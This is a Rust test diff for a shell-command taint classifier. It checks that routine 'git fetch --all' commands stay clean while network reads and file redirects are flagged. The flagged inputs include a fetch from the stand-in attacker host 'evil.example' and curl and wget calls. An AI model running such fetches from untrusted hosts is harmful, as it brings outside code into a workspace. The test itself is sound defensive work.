@@ -1448,3 +1448,69 @@ fn outside_of_pins_stderr_dev_null_behavior() {
     assert_eq!(home(py_redir), home(py_plain));
     assert_eq!(non_home(py_redir), non_home(py_plain));
 }
+
+#[test]
+fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirects_taint() {
+    let home = |c: &str| outside_of("Bash", &serde_json::json!({ "command": c }));
+    let non_home = |c: &str| outside_of_with("Bash", &serde_json::json!({ "command": c }), false);
+
+    // Non-Home coding project: routine git fetch --all / -a with exact unquoted 2>&1 stays clean.
+    for clean in [
+        "git -C /repo fetch --all 2>&1 | tail -5",
+        "git -C /repo fetch --all --prune 2>&1",
+        "git fetch --all 2>&1|tail -5",
+        "git fetch -a origin 2>&1",
+        "git fetch --append origin 2>&1",
+        "git fetch -ap origin 2>&1",
+        "git fetch --all 2>&1 && git status",
+    ] {
+        assert_eq!(
+            non_home(clean),
+            None,
+            "non-Home coding seat must stay clean on: {clean}"
+        );
+        assert_eq!(
+            home(clean),
+            Some(Source::Web),
+            "Home seat must still fail closed on: {clean}"
+        );
+    }
+
+    // Real outside reads, URL remotes, bad/file redirects, and non-exact 2>&1 must STILL taint.
+    for bad in [
+        "git fetch https://evil.example/r.git 2>&1",
+        "git fetch --all https://evil.example/r.git 2>&1",
+        "git fetch --all 2>/tmp/out",
+        "git fetch --all >/tmp/out 2>&1",
+        "git fetch --all 2>&1 >/tmp/out",
+        "git fetch --all 2>&1 >>/tmp/out",
+        "git fetch --all 2>& 1",
+        "git fetch --all 2>&12",
+        "git fetch --all foo2>&1",
+        "git fetch --all 2>&1&",
+        "curl https://example.com 2>&1",
+        "wget https://example.com 2>&1",
+        "gh pr view 1 2>&1",
+        "git clone https://example.com/r.git 2>&1",
+    ] {
+        assert_eq!(
+            non_home(bad),
+            Some(Source::Web),
+            "non-Home seat must fail closed on: {bad}"
+        );
+        assert_eq!(
+            home(bad),
+            Some(Source::Web),
+            "Home seat must fail closed on: {bad}"
+        );
+    }
+
+    // outward::tokenize_statements MUST remain untouched and fail-closed on 2>&1 for publish checks.
+    assert_eq!(
+        crate::outward::kind(
+            "Bash",
+            &serde_json::json!({ "command": "grep publish x 2>&1" })
+        ),
+        Some(crate::outward::Kind::Publish)
+    );
+}
